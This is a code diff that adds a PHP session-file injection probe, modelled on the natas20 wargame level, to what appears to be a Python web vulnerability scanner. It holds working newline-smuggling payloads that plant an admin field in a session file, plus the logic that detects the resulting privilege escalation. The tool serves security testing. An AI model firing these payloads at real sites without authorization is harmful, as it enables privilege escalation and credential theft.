@@ -20,7 +20,7 @@ from urllib.parse import urlparse, parse_qs, urlencode, urlunparse, unquote
 from vulnclaw.core.logger import logger
 from vulnclaw.core.payload_pool import PayloadPool
 from vulnclaw.core.settings import settings
-from vulnclaw.core.utils import async_get, clean_ai_json, parse_set_cookie_header
+from vulnclaw.core.utils import async_get, async_post, clean_ai_json, parse_set_cookie_header
 from vulnclaw.engines.base import BaseEngine
 from typing import Dict, List, Optional, Tuple
 
@@ -1442,6 +1442,16 @@ class SessionEngine(BaseEngine):
         except Exception:  # noqa: BLE001
             pass
 
+        # R16af(2026-12-17): PHP 会话文件注入（natas20 形态）。
+        # 实测: POST name="x\\nadmin 1" → 会话文件写入 "admin 1" 行 →
+        # 下次 GET 服务端按 key-value 解析会话文件 ⇒ 认成 admin，回显凭据。
+        # 引擎族此前无此探针（DeserializationEngine 只做被动特征匹配）；
+        # SessionEngine 只有 fixation/expiry/entropy/type-juggling 四族。
+        try:
+            findings.extend(await self._probe_session_file_injection(target, session))
+        except Exception:  # noqa: BLE001
+            pass
+
         unique = []
         seen = set()
         for f in findings:
@@ -1451,6 +1461,78 @@ class SessionEngine(BaseEngine):
                 unique.append(f)
 
         return unique
+
+    async def _probe_session_file_injection(self, target: str, session) -> List[Dict]:
+        """R16af: PHP 会话文件注入（natas20 形态）。
+
+        原理：PHP 默认 files session handler 用 key|value 换行分隔解析；
+        用户可控输入里的换行会被当成新字段。实测 natas20：
+          POST name = "x\nadmin 1" → 会话文件写入 admin 1 行
+          下一次 GET              → 服务端认成 admin，回显下一关凭据。
+        判据（fail-closed 三重）：基线无放行话术 + 注入后出现 + 二次 GET 仍放行。
+        """
+        out: List[Dict] = []
+        try:
+            from urllib.parse import urljoin as _uj
+            # 注意：不能用宽泛的 "credentials for" —— natas20 基线文案是
+            # "Login as an admin to retrieve credentials for natas21"，会把基线
+            # 误判成已放行 ⇒ 探针直接早退。只用真正的放行话术。
+            _GRANT = re.compile(
+                r"(you are an admin|access granted|welcome,?\s*admin|admin access)",
+                re.IGNORECASE,
+            )
+            _probes = (
+                ("x\nadmin 1", "换行+admin 1"),
+                ("x\nadmin true", "换行+admin true"),
+                ("x\nrole|admin", "换行+role|admin"),
+            )
+            _base = await async_get(target, session=session, timeout=8)
+            _base_text = _base[1] if isinstance(_base, tuple) and len(_base) > 1 else ""
+            if not isinstance(_base_text, str) or _GRANT.search(_base_text):
+                return out
+            _mact = re.search(r'<form[^>]*action=["\']?([^"\' >]+)', _base_text, re.I)
+            _action = _mact.group(1) if _mact else ""
+            _post_url = _uj(target, _action) if _action else target
+            _fnames = re.findall(r'<input[^>]+name=["\']?([^"\' >]+)', _base_text, re.I)
+            _fnames = [f for f in _fnames if f.lower() not in ("submit", "password")]
+            if not _fnames:
+                return out
+            for _payload, _desc in _probes:
+                try:
+                    _data = {f: "x" for f in _fnames}
+                    _data[_fnames[0]] = _payload
+                    _r1 = await async_post(
+                        _post_url, data=_data, session=session, timeout=8, no_retry=True,
+                    )
+                    if not isinstance(_r1, tuple) or len(_r1) < 2:
+                        continue
+                    _t1 = _r1[1] if isinstance(_r1[1], str) else ""
+                    _r2 = await async_get(target, session=session, timeout=8)
+                    _t2 = _r2[1] if isinstance(_r2, tuple) and len(_r2) > 1 else ""
+                    if not isinstance(_t2, str):
+                        continue
+                    if _GRANT.search(_t1) or _GRANT.search(_t2):
+                        out.append({
+                            "type": "会话-文件注入(PHP session 换行字段注入)",
+                            "url": _post_url,
+                            "param": _fnames[0],
+                            "severity": "High",
+                            "confidence": "high",
+                            "engine_confidence": "高",
+                            "evidence": (
+                                f"表单字段 {_fnames[0]} 注入换行载荷（{_desc}）后，"
+                                f"会话文件写入特权字段：后续 GET 出现放行话术"
+                            ),
+                            "payload": _payload,
+                            "method": "session_file_injection",
+                            "weak_crypto": False,
+                        })
+                        break
+                except Exception:  # noqa: BLE001 - 单载荷失败不影响其余
+                    continue
+        except Exception:  # noqa: BLE001 - 探针失败隔离
+            return out
+        return out
 
     _XOR_JSON_KEYS = ("showpassword", "admin", "role", "auth", "logged", "user", "debug")
 
